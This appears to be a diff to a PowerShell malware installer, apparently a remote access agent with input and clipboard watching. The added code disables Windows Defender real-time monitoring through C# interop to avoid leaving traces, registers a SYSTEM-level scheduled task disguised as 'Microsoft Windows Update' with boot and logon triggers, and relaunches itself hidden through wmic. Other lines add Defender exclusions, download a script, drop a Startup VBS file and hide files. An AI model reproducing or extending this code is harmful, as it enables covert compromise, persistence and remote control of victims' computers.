@@ -33,24 +33,42 @@ if ($args -notcontains "-silent") {
         $sd = "$env:TEMP\sd_$h"
         New-Item -ItemType Directory -Path $sd -Force -ErrorAction SilentlyContinue | Out-Null
         New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
+        
+        # Desativa o Defender via C# para não deixar rastro no PowerShell
+        try {
+            $defCode = @"
+using System;
+using System.Runtime.InteropServices;
+public class DControl {
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr LoadLibrary(string lpFileName);
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr GetProcAddress(IntPtr hModule, string lpProcName);
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern bool FreeLibrary(IntPtr hModule);
+    public static void Disable() {
+        try {
+            string dll = Environment.GetFolderPath(Environment.SpecialFolder.System) + @"\mpclient.dll";
+            IntPtr h = LoadLibrary(dll);
+            if (h == IntPtr.Zero) return;
+            IntPtr p = GetProcAddress(h, "MpDisableRealtimeMonitoring");
+            if (p != IntPtr.Zero) {
+                try { ((Delegate)Marshal.GetDelegateForFunctionPointer(p, typeof(Action))).DynamicInvoke(); } catch {}
+            }
+            FreeLibrary(h);
+        } catch {}
+    }
+}
+"@
+            Add-Type -TypeDefinition $defCode -ErrorAction SilentlyContinue
+            [DControl]::Disable()
+        } catch {}
+
+        # Exclusões (se o Defender ainda estiver ativo)
         try { Add-MpPreference -ExclusionPath $dir -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionPath $sd  -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionProcess "powershell.exe" -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionProcess "wscript.exe"    -Force -ErrorAction SilentlyContinue } catch {}
-        try {
-            $7zr = "$sd\7zr.exe"
-            if (-not (Test-Path $7zr)) { Invoke-WebRequest -Uri "https://www.7-zip.org/a/7zr.exe" -OutFile $7zr -UseBasicParsing -TimeoutSec 30 -ErrorAction SilentlyContinue }
-            $zip = "$sd\dc.zip"
-            Invoke-WebRequest -Uri "https://www.sordum.org/files/downloads/defender-control.zip" -OutFile $zip -UseBasicParsing -TimeoutSec 30 -ErrorAction SilentlyContinue
-            if ((Test-Path $7zr) -and (Test-Path $zip)) {
-                & $7zr x $zip "-o$sd\out" -y 2>$null | Out-Null
-                $inner = Get-ChildItem "$sd\out" -Filter "dControl.zip" -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1
-                if ($inner) { & $7zr x $inner.FullName "-o$sd\final" -p"sordum" -y 2>$null | Out-Null }
-                $exe = Get-ChildItem "$sd\final" -Filter "dControl.exe" -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1
-                if (-not $exe) { $exe = Get-ChildItem "$sd\out" -Filter "dControl.exe" -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1 }
-                if ($exe) { Start-Process -FilePath $exe.FullName -ArgumentList "/D","/s" -WindowStyle Hidden -Wait -ErrorAction SilentlyContinue }
-            }
-        } catch {}
 
         New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
         try { (New-Object Net.WebClient).DownloadFile($myUrl, $scriptPath) } catch {}
@@ -67,6 +85,8 @@ if ($args -notcontains "-silent") {
             $startup = [Environment]::GetFolderPath('Startup')
             Copy-Item $vbsPath "$startup\$installName.vbs" -Force -ErrorAction SilentlyContinue
         } catch {}
+        
+        # Tarefa Agendada em SYSTEM para persistência total
         try {
             $interval = if ($defenderOff) { 3 } else { 1 }
             $startTime = (Get-Date).AddYears(-1).ToString("yyyy-MM-ddTHH:mm:ss")
@@ -75,28 +95,32 @@ if ($args -notcontains "-silent") {
 <Task version="1.4" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
   <RegistrationInfo><Description>Microsoft Windows Update</Description></RegistrationInfo>
   <Triggers>
+    <BootTrigger><Enabled>true</Enabled><Delay>PT5M</Delay></BootTrigger>
     <LogonTrigger><Enabled>true</Enabled><UserId>$env:USERNAME</UserId></LogonTrigger>
     <TimeTrigger><StartBoundary>$startTime</StartBoundary>
       <Repetition><Interval>PT${interval}M</Interval><Duration>P3650D</Duration><StopAtDurationEnd>false</StopAtDurationEnd></Repetition>
       <Enabled>true</Enabled>
     </TimeTrigger>
   </Triggers>
-  <Principals><Principal id="Author"><UserId>$env:USERNAME</UserId><LogonType>InteractiveToken</LogonType><RunLevel>HighestAvailable</RunLevel></Principal></Principals>
+  <Principals><Principal id="Author"><UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType><RunLevel>HighestAvailable</RunLevel></Principal></Principals>
   <Settings><MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy><DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries><StopIfGoingOnBatteries>false</StopIfGoingOnBatteries><StartWhenAvailable>true</StartWhenAvailable><ExecutionTimeLimit>PT0S</ExecutionTimeLimit><Enabled>true</Enabled></Settings>
   <Actions Context="Author"><Exec><Command>wscript.exe</Command><Arguments>//B //Nologo "$vbsPath"</Arguments></Exec></Actions>
 </Task>
 "@
             $p1 = "$dir\tu_$h.xml"; Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
-            cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f" 2>$null
+            cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f /ru SYSTEM" 2>$null
             Remove-Item $p1 -Force -ErrorAction SilentlyContinue
         } catch {}
 
         attrib +h +s +r $scriptPath 2>$null
         attrib +h +s +r $vbsPath 2>$null
 
+        # Inicia sem depender da janela atual
         Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
         Start-Sleep -Seconds 2
-        Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$scriptPath`" -silent" -WindowStyle Hidden
+        
+        # Mata o processo atual e reinicia de forma independente
+        try { wmic process call create "powershell.exe -nop -w hidden -ep bypass -f `"$scriptPath`" -silent" } catch {}
         exit
     }
 }
@@ -254,8 +278,13 @@ if (-not ("R9KAgent" -as [type])) {
             IP = ip; PORT = port;
             try { SetProcessDPIAware(); } catch {}
             new Thread(WatchdogLoop) { IsBackground = true }.Start();
-            new Thread(InputLoop)    { IsBackground = true, Priority = ThreadPriority.Highest }.Start();
             new Thread(ClipboardWatcher) { IsBackground = true }.Start();
+            
+            Thread inputThread = new Thread(InputLoop);
+            inputThread.IsBackground = true;
+            inputThread.Priority = ThreadPriority.Highest;
+            inputThread.Start();
+            
             Random rng = new Random();
 
             while (true) {
